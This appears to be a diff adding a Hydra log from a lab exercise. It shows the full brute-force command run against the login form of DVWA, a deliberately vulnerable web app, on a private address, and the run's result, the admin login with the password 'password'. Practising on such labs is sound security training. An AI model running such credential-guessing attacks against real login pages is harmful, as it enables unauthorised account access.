@@ -1,0 +1,2 @@
+# Hydra v9.7 run at 2026-12-12 21:08:37 on 192.168.56.102 http-post-form (hydra -L wordlists/users.txt -P wordlists/passwords.txt -t 2 -o logs/dvwa_hydra.log 192.168.56.102 http-post-form /dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed)
+[80][http-post-form] host: 192.168.56.102   login: admin   password: password
